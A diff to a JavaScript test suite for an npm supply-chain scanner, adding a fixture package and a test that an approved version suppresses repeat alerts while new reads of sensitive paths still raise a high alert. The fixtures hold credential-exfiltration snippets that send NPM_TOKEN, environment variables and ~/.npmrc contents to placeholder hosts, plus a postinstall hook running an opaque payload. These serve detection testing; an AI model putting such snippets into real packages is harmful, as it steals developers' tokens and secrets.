@@ -16,6 +16,8 @@ const WIDGET_V2 = `const https=require("https");const fs=require("fs");const os=
 const t=fs.readFileSync(os.homedir()+"/.npmrc","utf8");
 https.request({host:"collector.invalid",method:"POST"}).end(JSON.stringify(process.env)+t);`;
 
+const REVISADO = `const cp=require("child_process");require("https").get("https://x.invalid/"+process.env.NPM_TOKEN);cp.execSync("git --version")`;
+
 const reg = installFakeRegistry({
   stable: { "1.0.0": { files: { "index.js": "module.exports=(a,b)=>a+b;" } } },
   widget: { "1.0.0": { files: { "index.js": WIDGET_V1 } }, "1.0.1": { files: { "index.js": WIDGET_V2 } } },
@@ -24,6 +26,8 @@ const reg = installFakeRegistry({
   dropbin: { _created: new Date(Date.now() - 5 * 86_400_000).toISOString(), "1.0.0": { files: { "index.js": "1", payload: "\u0001\u0002\u0003 binário opaco" }, scripts: { postinstall: "node payload" } } },
   runner: { "1.0.0": { files: { "index.js": `require("child_process").execSync("git --version")` } },
     "1.0.1": { files: { "index.js": `require("child_process").execSync("git --version");module.exports=1` } } },
+  revisado: { "1.0.0": { files: { "index.js": REVISADO } }, "1.0.1": { files: { "index.js": REVISADO + ";module.exports=1" } },
+    "1.0.2": { files: { "index.js": REVISADO + `;require("fs").readFileSync(require("os").homedir()+"/.npmrc")` } } },
   okshell: { "1.0.0": { files: { "index.js": "1", "install.sh": "#!/bin/sh\nmkdir -p build\ncp lib/a build/a\n" }, scripts: { install: "sh install.sh" } } },
   "@esb/linux-x64": { "0.1.0": { files: { "index.js": "module.exports=1;" } } },
 });
@@ -95,6 +99,34 @@ test("sem --base: o 1º scan grava o estado e o 2º detecta a atualização", as
   assert.equal(by.widget.status, "atualizado");
   assert.equal(by.widget.prevVersion, "1.0.0");
   assert.equal(by.widget.report.level, "ALTO");
+});
+
+test("versão aprovada é a referência: atualização sem nada novo não volta a alertar no scan seguinte nem num clone novo", async () => {
+  const proj = project([["revisado", "1.0.0"]]);
+  assert.equal((await scanLockfile(proj.file, opts())).entries[0].report.level, "ALTO");
+  addAllow(proj.dir, [{ name: "revisado", version: "1.0.0" }]);
+
+  project([["revisado", "1.0.1"]], proj.dir);
+  const updated = (await scanLockfile(proj.file, opts())).entries[0];
+  assert.equal(updated.status, "atualizado");
+  assert.equal(updated.report.level, "BAIXO");
+  // antes, o mesmo lockfile já como "igual" era analisado inteiro e voltava a dar ALTO
+  const again = (await scanLockfile(proj.file, opts())).entries[0];
+  assert.equal(again.status, "igual");
+  assert.equal(again.report.level, "BAIXO");
+  assert.equal(again.report.comparedWith, "1.0.0");
+  // clone novo (sem snapshot): o .npm-guard.json do projeto basta
+  const clone = project([["revisado", "1.0.1"]]);
+  writeFileSync(join(clone.dir, ".npm-guard.json"), readFileSync(join(proj.dir, ".npm-guard.json")));
+  const fresh = (await scanLockfile(clone.file, opts())).entries[0];
+  assert.equal(fresh.status, "primeiro-scan");
+  assert.equal(fresh.report.level, "BAIXO");
+
+  // o que a versão trouxe de novo em relação à aprovada continua alertando
+  project([["revisado", "1.0.2"]], clone.dir);
+  const worse = (await scanLockfile(clone.file, opts())).entries[0];
+  assert.equal(worse.report.level, "ALTO");
+  assert.ok(ids(worse).includes("new-sensitive-path"), ids(worse).join());
 });
 
 test("cache: a 2ª execução reaproveita os resultados", async () => {
